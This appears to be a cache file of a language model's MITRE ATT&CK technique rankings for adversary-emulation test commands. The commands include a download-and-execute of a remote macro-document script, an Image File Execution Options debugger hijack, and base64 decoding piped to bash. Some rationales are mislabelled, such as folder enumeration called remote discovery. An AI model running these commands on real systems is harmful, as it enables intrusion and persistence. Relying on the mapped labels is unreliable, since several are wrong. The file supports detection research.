@@ -1,0 +1,1210 @@
+{
+ "[\"bonsai-27b\", \"$end = (Get-Date).AddSeconds(#{duration_seconds})\\n1..#{cpu_threads} | ForEach-Object { Start-Job { param($t) while((Get-Date) -lt $t) { $i=0; while($i -lt 200000){$i++} } } -ArgumentList $end }\\nGet-Job | Wait-Job | Remove-Job\", [\"T1497.001\", \"T1685.002\", \"T1114.003\", \"T1027\", \"T1622\", \"T1685.005\", \"T1048.003\", \"T1110.001\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.95,
+    "name": "Obfuscated Files or Information",
+    "rationale": "The command uses PowerShell with dynamic variable interpolation and a busy-loop structure to consume CPU, which is a common method for obfuscating malicious intent or evading static analysis.",
+    "source": "llm",
+    "technique_id": "T1027"
+   },
+   {
+    "confidence": 0.4,
+    "name": "System Checks",
+    "rationale": "The script uses Get-Date and Get-Job to check system state and job status, which aligns with system checks, though the primary purpose appears to be resource consumption.",
+    "source": "llm",
+    "technique_id": "T1497.001"
+   },
+   {
+    "confidence": 0.2,
+    "name": "Debugger Evasion",
+    "rationale": "While debugger evasion is a possibility for any malicious script, there is no specific indicator of debugger detection or evasion in this command.",
+    "source": "llm",
+    "technique_id": "T1622"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Clear Windows Event Logs",
+    "rationale": "There is no command to clear event logs, so this technique is unlikely.",
+    "source": "llm",
+    "technique_id": "T1685.005"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Disable or Modify Cloud Log",
+    "rationale": "No interaction with cloud logging services is observed.",
+    "source": "llm",
+    "technique_id": "T1685.002"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Email Forwarding Rule",
+    "rationale": "No email-related commands are present.",
+    "source": "llm",
+    "technique_id": "T1114.003"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Exfiltration Over Unencrypted Non-C2 Protocol",
+    "rationale": "No data exfiltration mechanism is visible.",
+    "source": "llm",
+    "technique_id": "T1048.003"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Password Guessing",
+    "rationale": "No password guessing or credential access is attempted.",
+    "source": "llm",
+    "technique_id": "T1110.001"
+   }
+  ],
+  "raw": "{\"ranked\":[{\"technique_id\":\"T1027\",\"confidence\":0.95,\"rationale\":\"The command uses PowerShell with dynamic variable interpolation and a busy-loop structure to consume CPU, which is a common method for obfuscating malicious intent or evading static analysis.\"},{\"technique_id\":\"T1497.001\",\"confidence\":0.4,\"rationale\":\"The script uses Get-Date and Get-Job to check system state and job status, which aligns with system checks, though the primary purpose appears to be resource consumption.\"},{\"technique_id\":\"T1622\",\"confidence\":0.2,\"rationale\":\"While debugger evasion is a possibility for any malicious script, there is no specific indicator of debugger detection or evasion in this command.\"},{\"technique_id\":\"T1685.005\",\"confidence\":0.1,\"rationale\":\"There is no command to clear event logs, so this technique is unlikely.\"},{\"technique_id\":\"T1685.002\",\"confidence\":0.1,\"rationale\":\"No interaction with cloud logging services is observed.\"},{\"technique_id\":\"T1114.003\",\"confidence\":0.05,\"rationale\":\"No email-related commands are present.\"},{\"technique_id\":\"T1048.003\",\"confidence\":0.05,\"rationale\":\"No data exfiltration mechanism is visible.\"},{\"technique_id\":\"T1110.001\",\"confidence\":0.05,\"rationale\":\"No password guessing or credential access is attempted.\"}]}"
+ },
+ "[\"bonsai-27b\", \"$folderarray = @(\\\"Desktop\\\", \\\"Downloads\\\", \\\"Documents\\\", \\\"AppData/Local\\\", \\\"AppData/Roaming\\\")\\nGet-ChildItem -Path $env:homedrive -ErrorAction SilentlyContinue | Out-File -append #{File_to_output}\\nGet-ChildItem -Path $env:programfiles -erroraction silentlycontinue | Out-File -append #{File_to_output}\\nGet-ChildItem -Path \\\"${env:ProgramFiles(x86)}\\\" -erroraction silentlycontinue | Out-File -append #{File_to_output}\\n$UsersFolder = \\\"$env:homedrive\\\\Users\\\\\\\"\\nforeach ($directory in Get-ChildItem -Path $UsersFolder -ErrorAction SilentlyContinue)\\n{\\nforeach ($secondarydirectory in $folderarray)\\n {Get-ChildItem -Path \\\"$UsersFolder/$directory/$secondarydirectory\\\" -ErrorAction SilentlyContinue | Out-File -append #{File_to_output}}\\n}\\ncat #{File_to_output}\", [\"T1027.013\", \"T1685.002\", \"T1137.006\", \"T1018\", \"T1098\", \"T1218.004\", \"T1027\", \"T1110.003\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.95,
+    "name": "Remote System Discovery",
+    "rationale": "The command enumerates local user profiles, program files, and home directories, which is a classic form of local system discovery to map the environment.",
+    "source": "llm",
+    "technique_id": "T1018"
+   },
+   {
+    "confidence": 0.4,
+    "name": "Obfuscated Files or Information",
+    "rationale": "The use of a variable for the output filename and the append operation to a file could be part of an obfuscated or encoded file collection process, though it is less direct than discovery.",
+    "source": "llm",
+    "technique_id": "T1027"
+   },
+   {
+    "confidence": 0.3,
+    "name": "Encrypted/Encoded File",
+    "rationale": "Similar to T1027, the file output mechanism could be related to encrypted or encoded file handling, but the primary action is discovery.",
+    "source": "llm",
+    "technique_id": "T1027.013"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Add-ins",
+    "rationale": "No evidence of add-in manipulation is present in the command.",
+    "source": "llm",
+    "technique_id": "T1137.006"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Disable or Modify Cloud Log",
+    "rationale": "No interaction with cloud logging is observed.",
+    "source": "llm",
+    "technique_id": "T1685.002"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Account Manipulation",
+    "rationale": "No account manipulation is evident.",
+    "source": "llm",
+    "technique_id": "T1098"
+   },
+   {
+    "confidence": 0.1,
+    "name": "InstallUtil",
+    "rationale": "No use of InstallUtil is detected.",
+    "source": "llm",
+    "technique_id": "T1218.004"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Password Spraying",
+    "rationale": "No password spraying activity is shown.",
+    "source": "llm",
+    "technique_id": "T1110.003"
+   }
+  ],
+  "raw": "{\"ranked\":[{\"technique_id\":\"T1018\",\"confidence\":0.95,\"rationale\":\"The command enumerates local user profiles, program files, and home directories, which is a classic form of local system discovery to map the environment.\"},{\"technique_id\":\"T1027\",\"confidence\":0.4,\"rationale\":\"The use of a variable for the output filename and the append operation to a file could be part of an obfuscated or encoded file collection process, though it is less direct than discovery.\"},{\"technique_id\":\"T1027.013\",\"confidence\":0.3,\"rationale\":\"Similar to T1027, the file output mechanism could be related to encrypted or encoded file handling, but the primary action is discovery.\"},{\"technique_id\":\"T1137.006\",\"confidence\":0.1,\"rationale\":\"No evidence of add-in manipulation is present in the command.\"},{\"technique_id\":\"T1685.002\",\"confidence\":0.1,\"rationale\":\"No interaction with cloud logging is observed.\"},{\"technique_id\":\"T1098\",\"confidence\":0.1,\"rationale\":\"No account manipulation is evident.\"},{\"technique_id\":\"T1218.004\",\"confidence\":0.1,\"rationale\":\"No use of InstallUtil is detected.\"},{\"technique_id\":\"T1110.003\",\"confidence\":0.1,\"rationale\":\"No password spraying activity is shown.\"}]}"
+ },
+ "[\"bonsai-27b\", \"$macro = [System.IO.File]::ReadAllText(\\\"PathToAtomicsFolder\\\\T1564\\\\src\\\\T1564-macrocode.txt\\\")\\n$macro = $macro -replace \\\"aREPLACEMEa\\\", \\\"PathToAtomicsFolder\\\\T1564\\\\bin\\\\extractme.bin\\\"\\n[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\\nIEX (iwr \\\"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\\\" -UseBasicParsing)\\nInvoke-Maldoc -macroCode \\\"$macro\\\" -officeProduct \\\"Word\\\" -sub \\\"Extract\\\" -NoWrap\", [\"T1027.013\", \"T1137.006\", \"T1218.004\", \"T1204.002\", \"T1555.003\", \"T1018\", \"T1098\", \"T1105\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.95,
+    "name": "Malicious File",
+    "rationale": "The command explicitly downloads and executes Invoke-MalDoc, a known Atomic Red Team script for T1204.002 (Malicious File), which uses a Word macro to execute a payload.",
+    "source": "llm",
+    "technique_id": "T1204.002"
+   },
+   {
+    "confidence": 0.85,
+    "name": "Add-ins",
+    "rationale": "The script utilizes a Word macro (T1564 macro code) to trigger execution, which aligns with T1137.006 (Add-ins) as a method for executing malicious code via Office add-ins or macros.",
+    "source": "llm",
+    "technique_id": "T1137.006"
+   },
+   {
+    "confidence": 0.75,
+    "name": "Ingress Tool Transfer",
+    "rationale": "The command uses Invoke-WebRequest (iwr) to download the Invoke-MalDoc script from a remote repository, which is a clear instance of Ingress Tool Transfer.",
+    "source": "llm",
+    "technique_id": "T1105"
+   },
+   {
+    "confidence": 0.4,
+    "name": "Encrypted/Encoded File",
+    "rationale": "The command reads and modifies text files, but there is no explicit evidence of encryption or encoding of files for the purpose of evasion or execution in this specific snippet.",
+    "source": "llm",
+    "technique_id": "T1027.013"
+   },
+   {
+    "confidence": 0.1,
+    "name": "InstallUtil",
+    "rationale": "No use of InstallUtil.exe or similar .NET assembly execution via installutil is observed in the command.",
+    "source": "llm",
+    "technique_id": "T1218.004"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Credentials from Web Browsers",
+    "rationale": "No interaction with web browsers or credential theft from browser storage is evident.",
+    "source": "llm",
+    "technique_id": "T1555.003"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Remote System Discovery",
+    "rationale": "No system discovery commands (like ipconfig, whoami, etc.) are present.",
+    "source": "llm",
+    "technique_id": "T1018"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Account Manipulation",
+    "rationale": "No account manipulation or privilege escalation commands are observed.",
+    "source": "llm",
+    "technique_id": "T1098"
+   }
+  ],
+  "raw": "{\n  \"ranked\": [\n    {\n      \"technique_id\": \"T1204.002\",\n      \"confidence\": 0.95,\n      \"rationale\": \"The command explicitly downloads and executes Invoke-MalDoc, a known Atomic Red Team script for T1204.002 (Malicious File), which uses a Word macro to execute a payload.\"\n    },\n    {\n      \"technique_id\": \"T1137.006\",\n      \"confidence\": 0.85,\n      \"rationale\": \"The script utilizes a Word macro (T1564 macro code) to trigger execution, which aligns with T1137.006 (Add-ins) as a method for executing malicious code via Office add-ins or macros.\"\n    },\n    {\n      \"technique_id\": \"T1105\",\n      \"confidence\": 0.75,\n      \"rationale\": \"The command uses Invoke-WebRequest (iwr) to download the Invoke-MalDoc script from a remote repository, which is a clear instance of Ingress Tool Transfer.\"\n    },\n    {\n      \"technique_id\": \"T1027.013\",\n      \"confidence\": 0.4,\n      \"rationale\": \"The command reads and modifies text files, but there is no explicit evidence of encryption or encoding of files for the purpose of evasion or execution in this specific snippet.\"\n    },\n    {\n      \"technique_id\": \"T1218.004\",\n      \"confidence\": 0.1,\n      \"rationale\": \"No use of InstallUtil.exe or similar .NET assembly execution via installutil is observed in the command.\"\n    },\n    {\n      \"technique_id\": \"T1555.003\",\n      \"confidence\": 0.05,\n      \"rationale\": \"No interaction with web browsers or credential theft from browser storage is evident.\"\n    },\n    {\n      \"technique_id\": \"T1018\",\n      \"confidence\": 0.05,\n      \"rationale\": \"No system discovery commands (like ipconfig, whoami, etc.) are present.\"\n    },\n    {\n      \"technique_id\": \"T1098\",\n      \"confidence\": 0.05,\n      \"rationale\": \"No account manipulation or privilege escalation commands are observed.\"\n    }\n  ]\n}"
+ },
+ "[\"bonsai-27b\", \"Enable-PSRemoting -Force\", [\"T1219\", \"T1218.011\", \"T1056.001\", \"T1112\", \"T1553.003\", \"T1490\", \"T1685.006\", \"T1564.003\"]]": [
+  {
+   "confidence": 0.95,
+   "name": "Remote Access Tools",
+   "rationale": "Enabling PowerShell remoting is a direct action to establish a remote access channel, aligning with the use of remote access tools.",
+   "source": "llm",
+   "technique_id": "T1219"
+  },
+  {
+   "confidence": 0.15,
+   "name": "Hidden Window",
+   "rationale": "While remoting can be used to hide activity, the command itself is not a hidden window technique.",
+   "source": "llm",
+   "technique_id": "T1564.003"
+  },
+  {
+   "confidence": 0.1,
+   "name": "Modify Registry",
+   "rationale": "No registry modification is explicitly performed by this command.",
+   "source": "llm",
+   "technique_id": "T1112"
+  },
+  {
+   "confidence": 0.05,
+   "name": "Rundll32",
+   "rationale": "No rundll32 execution is involved.",
+   "source": "llm",
+   "technique_id": "T1218.011"
+  },
+  {
+   "confidence": 0.05,
+   "name": "Keylogging",
+   "rationale": "No keylogging is indicated.",
+   "source": "llm",
+   "technique_id": "T1056.001"
+  },
+  {
+   "confidence": 0.05,
+   "name": "SIP and Trust Provider Hijacking",
+   "rationale": "No SIP or trust provider hijacking is involved.",
+   "source": "llm",
+   "technique_id": "T1553.003"
+  },
+  {
+   "confidence": 0.05,
+   "name": "Inhibit System Recovery",
+   "rationale": "No system recovery inhibition is performed.",
+   "source": "llm",
+   "technique_id": "T1490"
+  },
+  {
+   "confidence": 0.05,
+   "name": "Clear Linux or Mac System Logs",
+   "rationale": "No log clearing is indicated.",
+   "source": "llm",
+   "technique_id": "T1685.006"
+  }
+ ],
+ "[\"bonsai-27b\", \"Get-Service -Name \\\"Remote Desktop Services\\\", \\\"Remote Desktop Configuration\\\"\", [\"T1219\", \"T1543.003\", \"T1555.003\", \"T1490\", \"T1615\", \"T1056.001\", \"T1112\", \"T1553.003\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.95,
+    "name": "Windows Service",
+    "rationale": "The command queries specific Windows services, which is a direct precursor to establishing persistence via service creation or modification.",
+    "source": "llm",
+    "technique_id": "T1543.003"
+   },
+   {
+    "confidence": 0.4,
+    "name": "Group Policy Discovery",
+    "rationale": "Service discovery is a form of system discovery, but T1615 specifically targets Group Policy, making it a weaker fit than T1543.003.",
+    "source": "llm",
+    "technique_id": "T1615"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Remote Access Tools",
+    "rationale": "Remote Access Tools are not directly indicated by a service query command.",
+    "source": "llm",
+    "technique_id": "T1219"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Inhibit System Recovery",
+    "rationale": "Inhibiting system recovery is unrelated to querying service names.",
+    "source": "llm",
+    "technique_id": "T1490"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Keylogging",
+    "rationale": "Keylogging is not suggested by a service enumeration command.",
+    "source": "llm",
+    "technique_id": "T1056.001"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Modify Registry",
+    "rationale": "Registry modification is not implied by a Get-Service command.",
+    "source": "llm",
+    "technique_id": "T1112"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Credentials from Web Browsers",
+    "rationale": "Web browser credential theft is unrelated to service discovery.",
+    "source": "llm",
+    "technique_id": "T1555.003"
+   },
+   {
+    "confidence": 0.05,
+    "name": "SIP and Trust Provider Hijacking",
+    "rationale": "SIP hijacking is unrelated to service enumeration.",
+    "source": "llm",
+    "technique_id": "T1553.003"
+   }
+  ],
+  "raw": "{\"ranked\":[{\"technique_id\":\"T1543.003\",\"confidence\":0.95,\"rationale\":\"The command queries specific Windows services, which is a direct precursor to establishing persistence via service creation or modification.\"},{\"technique_id\":\"T1615\",\"confidence\":0.4,\"rationale\":\"Service discovery is a form of system discovery, but T1615 specifically targets Group Policy, making it a weaker fit than T1543.003.\"},{\"technique_id\":\"T1219\",\"confidence\":0.1,\"rationale\":\"Remote Access Tools are not directly indicated by a service query command.\"},{\"technique_id\":\"T1490\",\"confidence\":0.05,\"rationale\":\"Inhibiting system recovery is unrelated to querying service names.\"},{\"technique_id\":\"T1056.001\",\"confidence\":0.05,\"rationale\":\"Keylogging is not suggested by a service enumeration command.\"},{\"technique_id\":\"T1112\",\"confidence\":0.05,\"rationale\":\"Registry modification is not implied by a Get-Service command.\"},{\"technique_id\":\"T1555.003\",\"confidence\":0.05,\"rationale\":\"Web browser credential theft is unrelated to service discovery.\"},{\"technique_id\":\"T1553.003\",\"confidence\":0.05,\"rationale\":\"SIP hijacking is unrelated to service enumeration.\"}]}"
+ },
+ "[\"bonsai-27b\", \"Invoke-ATHCompiledHelp -InfoTechStorageHandler #{infotech_storage_handler} -HHFilePath #{hh_file_path} -CHMFilePath #{chm_file_path}\", [\"T1218.011\", \"T1219\", \"T1059.001\", \"T1069.002\", \"T1134.004\", \"T1543.003\", \"T1555.003\", \"T1071.004\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.95,
+    "name": "PowerShell",
+    "rationale": "The command is a PowerShell invocation, directly mapping to the use of PowerShell for execution.",
+    "source": "llm",
+    "technique_id": "T1059.001"
+   },
+   {
+    "confidence": 0.45,
+    "name": "Rundll32",
+    "rationale": "The command name 'Invoke-ATHCompiledHelp' suggests the use of a compiled helper or DLL, which is often executed via Rundll32 or similar binaries to bypass detection.",
+    "source": "llm",
+    "technique_id": "T1218.011"
+   },
+   {
+    "confidence": 0.2,
+    "name": "Remote Access Tools",
+    "rationale": "While the command involves file paths, there is no explicit indication of a remote access tool being used.",
+    "source": "llm",
+    "technique_id": "T1219"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Parent PID Spoofing",
+    "rationale": "No evidence of process injection or parent PID spoofing is present in the command.",
+    "source": "llm",
+    "technique_id": "T1134.004"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Windows Service",
+    "rationale": "No indication of service creation or modification is visible.",
+    "source": "llm",
+    "technique_id": "T1543.003"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Domain Groups",
+    "rationale": "No domain group enumeration is suggested by the command.",
+    "source": "llm",
+    "technique_id": "T1069.002"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Credentials from Web Browsers",
+    "rationale": "No web browser credential access is implied.",
+    "source": "llm",
+    "technique_id": "T1555.003"
+   },
+   {
+    "confidence": 0.05,
+    "name": "DNS",
+    "rationale": "No DNS-based C2 or discovery is indicated.",
+    "source": "llm",
+    "technique_id": "T1071.004"
+   }
+  ],
+  "raw": "{\n  \"ranked\": [\n    {\n      \"technique_id\": \"T1059.001\",\n      \"confidence\": 0.95,\n      \"rationale\": \"The command is a PowerShell invocation, directly mapping to the use of PowerShell for execution.\"\n    },\n    {\n      \"technique_id\": \"T1218.011\",\n      \"confidence\": 0.45,\n      \"rationale\": \"The command name 'Invoke-ATHCompiledHelp' suggests the use of a compiled helper or DLL, which is often executed via Rundll32 or similar binaries to bypass detection.\"\n    },\n    {\n      \"technique_id\": \"T1219\",\n      \"confidence\": 0.2,\n      \"rationale\": \"While the command involves file paths, there is no explicit indication of a remote access tool being used.\"\n    },\n    {\n      \"technique_id\": \"T1134.004\",\n      \"confidence\": 0.1,\n      \"rationale\": \"No evidence of process injection or parent PID spoofing is present in the command.\"\n    },\n    {\n      \"technique_id\": \"T1543.003\",\n      \"confidence\": 0.1,\n      \"rationale\": \"No indication of service creation or modification is visible.\"\n    },\n    {\n      \"technique_id\": \"T1069.002\",\n      \"confidence\": 0.05,\n      \"rationale\": \"No domain group enumeration is suggested by the command.\"\n    },\n    {\n      \"technique_id\": \"T1555.003\",\n      \"confidence\": 0.05,\n      \"rationale\": \"No web browser credential access is implied.\"\n    },\n    {\n      \"technique_id\": \"T1071.004\",\n      \"confidence\": 0.05,\n      \"rationale\": \"No DNS-based C2 or discovery is indicated.\"\n    }\n  ]\n}"
+ },
+ "[\"bonsai-27b\", \"REG ADD \\\"HKLM\\\\SOFTWARE\\\\Microsoft\\\\Windows NT\\\\CurrentVersion\\\\Image File Execution Options\\\\#{target_binary}\\\" /v Debugger /d \\\"#{payload_binary}\\\"\", [\"T1112\", \"T1547.004\", \"T1543.003\", \"T1569.002\", \"T1547.014\", \"T1685\", \"T1068\", \"T1685.001\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.95,
+    "name": "Modify Registry",
+    "rationale": "The command directly modifies the Windows Registry to alter the debugger path for a specific binary, which is the primary action of T1112.",
+    "source": "llm",
+    "technique_id": "T1112"
+   },
+   {
+    "confidence": 0.85,
+    "name": "Winlogon Helper DLL",
+    "rationale": "Modifying the Debugger value in Image File Execution Options is a specific implementation of Winlogon Helper DLL or debugger hijacking techniques to execute code when a target process launches.",
+    "source": "llm",
+    "technique_id": "T1547.004"
+   },
+   {
+    "confidence": 0.4,
+    "name": "Active Setup",
+    "rationale": "While Active Setup involves registry modifications, it typically targets specific keys like 'Active Setup' or 'Uninstall' rather than the Debugger value in IFE.",
+    "source": "llm",
+    "technique_id": "T1547.014"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Windows Service",
+    "rationale": "This technique involves creating or modifying services, which is not what the command does.",
+    "source": "llm",
+    "technique_id": "T1543.003"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Service Execution",
+    "rationale": "This involves executing services, not modifying registry keys for debugger hijacking.",
+    "source": "llm",
+    "technique_id": "T1569.002"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Disable or Modify Tools",
+    "rationale": "This technique is about disabling security tools, which is not the primary action here.",
+    "source": "llm",
+    "technique_id": "T1685"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Exploitation for Privilege Escalation",
+    "rationale": "This involves exploiting vulnerabilities for privilege escalation, which is not directly indicated by the command.",
+    "source": "llm",
+    "technique_id": "T1068"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Disable or Modify Windows Event Log",
+    "rationale": "This involves modifying event logs, which is not what the command does.",
+    "source": "llm",
+    "technique_id": "T1685.001"
+   }
+  ],
+  "raw": "{\n  \"ranked\": [\n    {\n      \"technique_id\": \"T1112\",\n      \"confidence\": 0.95,\n      \"rationale\": \"The command directly modifies the Windows Registry to alter the debugger path for a specific binary, which is the primary action of T1112.\"\n    },\n    {\n      \"technique_id\": \"T1547.004\",\n      \"confidence\": 0.85,\n      \"rationale\": \"Modifying the Debugger value in Image File Execution Options is a specific implementation of Winlogon Helper DLL or debugger hijacking techniques to execute code when a target process launches.\"\n    },\n    {\n      \"technique_id\": \"T1547.014\",\n      \"confidence\": 0.4,\n      \"rationale\": \"While Active Setup involves registry modifications, it typically targets specific keys like 'Active Setup' or 'Uninstall' rather than the Debugger value in IFE.\"\n    },\n    {\n      \"technique_id\": \"T1543.003\",\n      \"confidence\": 0.1,\n      \"rationale\": \"This technique involves creating or modifying services, which is not what the command does.\"\n    },\n    {\n      \"technique_id\": \"T1569.002\",\n      \"confidence\": 0.1,\n      \"rationale\": \"This involves executing services, not modifying registry keys for debugger hijacking.\"\n    },\n    {\n      \"technique_id\": \"T1685\",\n      \"confidence\": 0.05,\n      \"rationale\": \"This technique is about disabling security tools, which is not the primary action here.\"\n    },\n    {\n      \"technique_id\": \"T1068\",\n      \"confidence\": 0.05,\n      \"rationale\": \"This involves exploiting vulnerabilities for privilege escalation, which is not directly indicated by the command.\"\n    },\n    {\n      \"technique_id\": \"T1685.001\",\n      \"confidence\": 0.05,\n      \"rationale\": \"This involves modifying event logs, which is not what the command does.\"\n    }\n  ]\n}"
+ },
+ "[\"bonsai-27b\", \"TMPFILE=$(mktemp)\\necho \\\"id\\\" > $TMPFILE\\nbash $TMPFILE\", [\"T1027.004\", \"T1082\", \"T1552.003\", \"T1059.004\", \"T1030\", \"T1087.001\", \"T1222.002\", \"T1040\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.95,
+    "name": "Unix Shell",
+    "rationale": "The command explicitly uses the bash shell to execute a script created via mktemp, which is the primary indicator of Unix Shell execution.",
+    "source": "llm",
+    "technique_id": "T1059.004"
+   },
+   {
+    "confidence": 0.4,
+    "name": "System Information Discovery",
+    "rationale": "The command executes 'id', a standard utility used for system and user information discovery, though it is wrapped in a shell execution context.",
+    "source": "llm",
+    "technique_id": "T1082"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Compile After Delivery",
+    "rationale": "While a temporary file is created, the command does not involve compiling code, only writing a simple string and executing it.",
+    "source": "llm",
+    "technique_id": "T1027.004"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Shell History",
+    "rationale": "No interaction with shell history files is observed in the command.",
+    "source": "llm",
+    "technique_id": "T1552.003"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Local Account",
+    "rationale": "The 'id' command can reveal local account information, but it is a weak signal compared to direct execution.",
+    "source": "llm",
+    "technique_id": "T1087.001"
+   },
+   {
+    "confidence": 0.02,
+    "name": "Linux and Mac Permissions",
+    "rationale": "No modification of Linux or Mac permissions is performed.",
+    "source": "llm",
+    "technique_id": "T1222.002"
+   },
+   {
+    "confidence": 0.01,
+    "name": "Data Transfer Size Limits",
+    "rationale": "No network data transfer or size limits are involved.",
+    "source": "llm",
+    "technique_id": "T1030"
+   },
+   {
+    "confidence": 0.01,
+    "name": "Network Sniffing",
+    "rationale": "No network sniffing or packet capture is indicated.",
+    "source": "llm",
+    "technique_id": "T1040"
+   }
+  ],
+  "raw": "{\n  \"ranked\": [\n    {\n      \"technique_id\": \"T1059.004\",\n      \"confidence\": 0.95,\n      \"rationale\": \"The command explicitly uses the bash shell to execute a script created via mktemp, which is the primary indicator of Unix Shell execution.\"\n    },\n    {\n      \"technique_id\": \"T1082\",\n      \"confidence\": 0.4,\n      \"rationale\": \"The command executes 'id', a standard utility used for system and user information discovery, though it is wrapped in a shell execution context.\"\n    },\n    {\n      \"technique_id\": \"T1027.004\",\n      \"confidence\": 0.1,\n      \"rationale\": \"While a temporary file is created, the command does not involve compiling code, only writing a simple string and executing it.\"\n    },\n    {\n      \"technique_id\": \"T1552.003\",\n      \"confidence\": 0.05,\n      \"rationale\": \"No interaction with shell history files is observed in the command.\"\n    },\n    {\n      \"technique_id\": \"T1087.001\",\n      \"confidence\": 0.05,\n      \"rationale\": \"The 'id' command can reveal local account information, but it is a weak signal compared to direct execution.\"\n    },\n    {\n      \"technique_id\": \"T1222.002\",\n      \"confidence\": 0.02,\n      \"rationale\": \"No modification of Linux or Mac permissions is performed.\"\n    },\n    {\n      \"technique_id\": \"T1030\",\n      \"confidence\": 0.01,\n      \"rationale\": \"No network data transfer or size limits are involved.\"\n    },\n    {\n      \"technique_id\": \"T1040\",\n      \"confidence\": 0.01,\n      \"rationale\": \"No network sniffing or packet capture is indicated.\"\n    }\n  ]\n}"
+ },
+ "[\"bonsai-27b\", \"[ \\\"$(uname)\\\" = 'FreeBSD' ] && encodecmd=\\\"b64encode -r -\\\" && decodecmd=\\\"b64decode -r\\\" || encodecmd=\\\"base64 -w 0\\\" && decodecmd=\\\"base64 -d\\\"\\nART=$(echo -n \\\"id\\\" | $encodecmd)\\necho \\\"\\\\$ART=$ART\\\"\\necho -n \\\"$ART\\\" | $decodecmd |/bin/bash\\nunset ART\", [\"T1497.001\", \"T1552.004\", \"T1027.013\", \"T1552.001\", \"T1204.002\", \"T1555.003\", \"T1046\", \"T1049\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.95,
+    "name": "Encrypted/Encoded File",
+    "rationale": "The command explicitly uses base64 encoding/decoding to obfuscate the payload 'id' before execution, which is a direct implementation of Encoded File techniques to evade detection.",
+    "source": "llm",
+    "technique_id": "T1027.013"
+   },
+   {
+    "confidence": 0.6,
+    "name": "System Checks",
+    "rationale": "The command uses 'uname' to check the operating system (FreeBSD) to determine the appropriate encoding command, which aligns with System Checks for environment adaptation.",
+    "source": "llm",
+    "technique_id": "T1497.001"
+   },
+   {
+    "confidence": 0.3,
+    "name": "Malicious File",
+    "rationale": "While the command executes a payload, it does not involve a malicious file on disk, making this a weak fit compared to the explicit encoding behavior.",
+    "source": "llm",
+    "technique_id": "T1204.002"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Private Keys",
+    "rationale": "No private keys are involved in the command; the payload is simply 'id'.",
+    "source": "llm",
+    "technique_id": "T1552.004"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Credentials In Files",
+    "rationale": "No credentials are being accessed from files; the command is self-contained.",
+    "source": "llm",
+    "technique_id": "T1552.001"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Credentials from Web Browsers",
+    "rationale": "No web browser credentials are involved.",
+    "source": "llm",
+    "technique_id": "T1555.003"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Network Service Discovery",
+    "rationale": "No network service discovery is performed.",
+    "source": "llm",
+    "technique_id": "T1046"
+   },
+   {
+    "confidence": 0.05,
+    "name": "System Network Connections Discovery",
+    "rationale": "No system network connections discovery is performed.",
+    "source": "llm",
+    "technique_id": "T1049"
+   }
+  ],
+  "raw": "{\n  \"ranked\": [\n    {\n      \"technique_id\": \"T1027.013\",\n      \"confidence\": 0.95,\n      \"rationale\": \"The command explicitly uses base64 encoding/decoding to obfuscate the payload 'id' before execution, which is a direct implementation of Encoded File techniques to evade detection.\"\n    },\n    {\n      \"technique_id\": \"T1497.001\",\n      \"confidence\": 0.6,\n      \"rationale\": \"The command uses 'uname' to check the operating system (FreeBSD) to determine the appropriate encoding command, which aligns with System Checks for environment adaptation.\"\n    },\n    {\n      \"technique_id\": \"T1204.002\",\n      \"confidence\": 0.3,\n      \"rationale\": \"While the command executes a payload, it does not involve a malicious file on disk, making this a weak fit compared to the explicit encoding behavior.\"\n    },\n    {\n      \"technique_id\": \"T1552.004\",\n      \"confidence\": 0.1,\n      \"rationale\": \"No private keys are involved in the command; the payload is simply 'id'.\"\n    },\n    {\n      \"technique_id\": \"T1552.001\",\n      \"confidence\": 0.1,\n      \"rationale\": \"No credentials are being accessed from files; the command is self-contained.\"\n    },\n    {\n      \"technique_id\": \"T1555.003\",\n      \"confidence\": 0.05,\n      \"rationale\": \"No web browser credentials are involved.\"\n    },\n    {\n      \"technique_id\": \"T1046\",\n      \"confidence\": 0.05,\n      \"rationale\": \"No network service discovery is performed.\"\n    },\n    {\n      \"technique_id\": \"T1049\",\n      \"confidence\": 0.05,\n      \"rationale\": \"No system network connections discovery is performed.\"\n    }\n  ]\n}"
+ },
